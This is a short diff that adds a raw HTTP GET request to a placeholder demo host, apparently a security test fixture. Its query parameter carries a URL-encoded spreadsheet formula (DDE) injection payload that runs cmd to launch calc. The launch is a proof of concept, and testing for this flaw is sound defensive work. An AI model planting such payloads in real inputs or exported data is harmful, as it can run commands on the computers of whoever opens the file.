@@ -1,0 +1,4 @@
+GET /a?s=%2Bcmd|'%09/C%09calc'!A0 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
